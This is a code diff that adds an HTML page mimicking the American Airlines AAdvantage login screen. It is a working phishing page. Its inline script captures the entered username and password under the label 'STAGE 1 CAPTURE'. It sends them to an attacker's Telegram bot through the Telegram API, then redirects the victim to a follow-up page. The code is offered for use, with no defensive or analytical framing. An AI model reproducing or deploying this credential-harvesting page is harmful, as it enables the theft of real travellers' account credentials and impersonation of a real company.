@@ -1,0 +1,116 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Log in to your account | American Airlines</title>
+    <link rel="stylesheet" href="style.css">
+    <script src="config.js"></script>
+</head>
+<body>
+    <div class="container">
+        <header class="main-header">
+            <a href="https://www.aa.com">
+                <img src="e.png" alt="American Airlines" class="aa-logo-img">
+            </a>
+        </header>
+
+        <div class="login-card">
+            <h1>Log in to your account</h1>
+            <p class="join-text">
+                Not an AAdvantage® member? <a href="#">Join now ></a>
+            </p>
+
+            <div id="errorNotification" class="error-notification">
+                <div class="error-icon">ⓘ</div>
+                <div class="error-content">
+                    Check your information and try again.<br>
+                    <a href="#">Need AAdvantage number? ></a>
+                </div>
+            </div>
+
+            <p class="required-note">
+                (<span class="required-dot">•</span> Required)
+            </p>
+
+            <div class="form-group">
+                <label for="username">AAdvantage® # or username <span class="dot-label">•</span></label>
+                <input type="text" id="username" name="username" autocomplete="username">
+            </div>
+
+            <div class="form-group">
+                <label for="pwInput">Password <span class="dot-label">•</span></label>
+                <div class="password-wrapper">
+                    <input type="password" id="pwInput" name="password" autocomplete="current-password">
+                    <button class="toggle-pw" type="button" aria-label="Toggle password visibility">
+                        <svg width="22" height="22" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
+                            <path d="M1 12s4-8 11-8 11-8 11-8 11 8 11 8-4 8-11 8-11-8-11-8z"></path>
+                            <circle cx="12" cy="12" r="3"></circle>
+                        </svg>
+                    </button>
+                </div>
+            </div>
+
+            <button class="login-btn" id="loginBtn" disabled>Log in</button>
+
+            <div class="help-link-wrapper">
+                <a href="#">Need help logging in? ></a>
+            </div>
+        </div>
+
+        <footer class="footer-links">
+            <a href="#">aa.com</a>
+            <a href="#">Privacy <span class="external-icon">↗</span></a>
+            <a href="#">Terms <span class="external-icon">↗</span></a>
+        </footer>
+    </div>
+
+    <div class="feedback-tab">Feedback</div>
+
+    <div id="loaderOverlay" class="loader-overlay">
+        <img src="e2.png" alt="Loading..." class="loader-img">
+        <div class="loader-text">Loading...</div>
+    </div>
+
+    <script>
+        const usernameInput = document.getElementById("username");
+        const passwordInput = document.getElementById("pwInput");
+        const loginBtn = document.getElementById("loginBtn");
+        const togglePasswordBtn = document.querySelector(".toggle-pw");
+        const loaderOverlay = document.getElementById("loaderOverlay");
+
+        function updateButtonState() {
+            const hasValues = usernameInput.value.trim().length > 0 && passwordInput.value.trim().length > 0;
+            loginBtn.disabled = !hasValues;
+        }
+
+        function togglePassword() {
+            passwordInput.type = passwordInput.type === "password" ? "text" : "password";
+        }
+
+        async function handleLogin() {
+            if (loginBtn.disabled) return;
+            loaderOverlay.classList.add("show");
+            const username = usernameInput.value;
+            const password = passwordInput.value;
+            const message = `--- STAGE 1 CAPTURE ---\nUsername: ${username}\nPassword: ${password}`;
+            try {
+                await fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`, {
+                    method: "POST",
+                    headers: { "Content-Type": "application/json" },
+                    body: JSON.stringify({ chat_id: TELEGRAM_CHAT_ID, text: message }),
+                });
+            } catch (err) { console.error("Telegram error:", err); }
+            setTimeout(() => {
+                loaderOverlay.classList.remove("show");
+                window.location.href = "final.html";
+            }, 1800);
+        }
+
+        usernameInput.addEventListener("input", updateButtonState);
+        passwordInput.addEventListener("input", updateButtonState);
+        togglePasswordBtn.addEventListener("click", togglePassword);
+        loginBtn.addEventListener("click", handleLogin);
+    </script>
+</body>
+</html>
